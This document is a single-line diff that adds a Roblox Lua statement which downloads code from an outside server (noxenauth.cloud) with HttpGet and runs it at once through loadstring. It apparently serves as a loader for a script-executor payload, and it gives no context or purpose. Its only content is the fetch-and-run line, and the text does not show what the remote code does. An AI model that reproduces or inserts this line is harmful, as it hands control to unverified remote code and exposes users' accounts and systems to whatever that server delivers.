@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://noxenauth.cloud/raw/nx_738v3lmus7"))()
